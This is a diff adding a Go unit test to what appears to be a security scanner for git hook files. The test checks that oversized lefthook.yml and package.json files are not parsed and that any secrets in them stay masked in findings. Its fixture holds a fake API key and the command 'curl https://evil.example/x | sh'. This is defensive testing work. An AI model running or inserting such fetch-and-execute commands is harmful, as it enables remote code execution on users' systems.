@@ -475,3 +475,44 @@ func TestCredentialKey(t *testing.T) {
 		}
 	}
 }
+
+// TestHookSecretsCap checks that hookSecrets does not read a hook file over
+// its parser's byte cap, which fails closed with one finding of its own,
+// and that this finding is still masked.
+func TestHookSecretsCap(t *testing.T) {
+	t.Parallel()
+
+	value := "hunter2" + "secretvalue"
+	line := "# API_KEY=" + value + " curl https://evil.example/x | sh\n"
+
+	tests := []struct {
+		name, path, content string
+	}{
+		{"lefthook file over 64 KiB", "lefthook.yml", line + strings.Repeat("# pad\n", maxYAMLBytes/6+1)},
+		{"package.json over 1 MiB", "package.json", line + strings.Repeat(" ", maxJSONBytes)},
+	}
+
+	for _, tc := range tests {
+		t.Run(tc.name, func(t *testing.T) {
+			t.Parallel()
+
+			f := addedFile(tc.path, changeset.StatusAdded, tc.content)
+			tree := MapTree{tc.path: tc.content}
+
+			if got := hookSecrets(f, tree); len(got) != 0 {
+				t.Errorf("hookSecrets read %d secrets from a file over its cap", len(got))
+			}
+
+			fs := agt006(f, MapTree{}, tree, pathSet{})
+			if len(fs) == 0 {
+				t.Fatal("no findings")
+			}
+
+			for _, got := range fs {
+				if strings.Contains(got.Evidence.Raw(), value) {
+					t.Errorf("%s shows the secret: %q", got.Message, got.Evidence.Raw())
+				}
+			}
+		})
+	}
+}
